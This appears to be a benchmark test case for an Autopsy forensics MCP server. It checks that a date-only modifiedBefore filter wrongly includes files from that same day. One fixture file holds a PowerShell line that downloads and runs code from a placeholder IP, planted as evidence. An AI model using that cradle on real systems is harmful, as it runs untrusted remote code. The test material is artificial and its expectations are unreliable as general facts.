@@ -1,0 +1,74 @@
+# Matrix case P2055-071: query_files describes modifiedBefore as "files
+# with mtime before this date", but parseTimeArg (TskQueryService.java
+# 1438-1451) turns a date-only value for a *Before or endTime argument into
+# 23:59:59Z of that day, so modifiedBefore 2012-03-02 also returns files
+# modified on 2 March. The local-date side of the case (a date is taken as a
+# UTC day) is not shown here.
+case_id: P2055-071
+problem: P2055
+server: autopsy
+variant: autopsy-cb3dacd
+commit: cb3dacdcad67abe7cf863c74f10dcdb8e25a5c21
+display: response
+level: mcp
+realism: common
+realism_ko: "\"이 날짜 이전에 수정된 파일\"을 날짜만 주고 찾는 것은 흔한 질의다. 사건 당일을 기준으로 앞뒤를 나눠 볼 때 그대로 쓰인다."
+coverage: "partial: the end of day expansion of a date-only *Before value; the reading of a date as a UTC day, against the data source's time zone, is not shown"
+coverage_ko: "날짜만 준 `*Before` 값이 그날 끝까지 늘어나는 부분만 보였다. 날짜를 UTC 기준 하루로 보는 부분은 보이지 않았다."
+summary: "query_files with modifiedBefore 2012-03-02, described as \"files with mtime before this date\", returns meeting_notes.txt modified at 2012-03-02T10:30:00Z and svc_update.ps1 is the only one left out; the date was taken as 2012-03-02T23:59:59Z."
+summary_ko: "`modifiedBefore`에 2012-03-02를 주었더니 그날 10:30에 수정된 회의록도 나왔다. \"이 날짜 이전\"이 그날 하루를 포함한다."
+symptom_ko: "`modifiedBefore: 2012-03-02`로 찾으면 3월 1일의 계획서와 함께 3월 2일 10:30에 수정된 회의록이 나온다. 서버가 날짜를 그날 23:59:59Z로 늘렸기 때문이다. 도구 정의에는 이런 처리가 적혀 있지 않다."
+expected_ko: "\"before this date\"라면 그날 0시 전까지만 돌려주거나, 그날을 포함한다고 정의에 밝혀야 한다."
+impact_ko: "모델은 사건 당일의 파일을 그 전날까지의 활동으로 볼 수 있다. 사건 전후를 나누는 시간 순서가 틀어질 수 있다."
+setup_ko: "회의록(3월 2일 10:30 수정), 계획서(3월 1일), PowerShell 스크립트(3월 3일)를 담은 FAT 디스크 이미지로 사건을 만들었다."
+fixture:
+  - path: files/Users/alice/Documents/meeting_notes.txt
+    mtime: "2012-03-02T10:30:00Z"
+    text: "Q1 vendor meeting - wire transfer approved by J. Kim\n"
+  - path: files/Users/alice/Documents/plan.txt
+    mtime: "2012-03-01T16:00:00Z"
+    text: "migration plan draft\n"
+  - path: files/Windows/Temp/svc_update.ps1
+    mtime: "2012-03-03T02:14:00Z"
+    text: "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a')\n"
+services:
+  # The case, made as Autopsy's add-image task makes it: the files under
+  # ${EVIDENCE}/files are copied (with their modification times) into a FAT
+  # image, and make-case.sh adds that image to a new case database
+  # ${EVIDENCE}/autopsy.db, which the server opens. No ingest modules run.
+  # The service then only holds port 18990, so the server starts after the
+  # case is made.
+  - name: make-case.sh
+    args: ["${EVIDENCE}"]
+    ready_port: 18990
+    ready_timeout_s: 240
+    text: |
+      #!/bin/sh
+      set -eu
+      ev=$1
+      mkfs.fat -C -n EVIDENCE "$ev/disk.img" 32768 >/dev/null
+      # one entry at a time in name order, so the directory order is the same on every run
+      cd "$ev/files"
+      find . -mindepth 1 | LC_ALL=C sort | while IFS= read -r p; do
+          if [ -d "$p" ]; then mmd -i "$ev/disk.img" "::/${p#./}"; else mcopy -m -i "$ev/disk.img" "$p" "::/${p#./}"; fi
+      done
+      cd /
+      /opt/autopsy-bench/make-case.sh "$ev/autopsy.db" "$ev/disk.img" UTC >&2
+      exec python3 -c 'import socket
+      s = socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+      s.bind(("127.0.0.1", 18990)); s.listen()
+      while True: s.accept()[0].close()'
+steps:
+  - tool: query_files
+    note_ko: "결함 호출: 3월 2일 이전에 수정된 파일"
+    args: {modifiedBefore: "2012-03-02", isDirectory: false}
+expect:
+  - step: 1
+    note_ko: "3월 2일 10:30에 수정된 회의록이 들어 있다"
+    regex: "\"name\": \"meeting_notes.txt\"[\\s\\S]*?\"modifiedTime\": \"2012-03-02T10:30:00Z\""
+  - step: 1
+    note_ko: "3월 1일 계획서도 나온다 (정상)"
+    contains: "\"name\": \"plan.txt\""
+  - step: 1
+    note_ko: "3월 3일 스크립트는 빠진다 (정상)"
+    not_contains: "svc_update.ps1"
